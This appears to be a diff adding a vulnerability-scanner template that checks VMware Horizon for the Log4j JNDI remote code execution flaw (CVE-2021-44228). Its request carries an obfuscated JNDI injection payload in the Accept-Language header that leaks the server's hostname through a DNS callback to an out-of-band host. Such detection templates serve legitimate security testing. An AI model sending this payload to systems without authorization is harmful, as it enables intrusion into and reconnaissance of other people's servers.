@@ -1,0 +1,40 @@
+id: vmware-horizon-log4j-rce
+info:
+  name: VMware Horizon - JNDI Remote Code Execution (Apache Log4j)
+  severity: critical
+  tags:
+  - cve
+  - cve2021
+  - rce
+  - jndi
+  - log4j
+  - horizon
+  - vmware
+  - oast
+  - kev
+  - vuln
+  cve: CVE-2021-44228
+requests:
+- raw:
+  - 'GET /portal/info.jsp HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Accept-Language: ${jndi:${lower:d}n${lower:s}://${env:hostName}.{{interactsh-url}}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: regex
+    part: all
+    condition: or
+    regex:
+    - ([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+
+fingerprint:
+  technologies:
+  - vmware
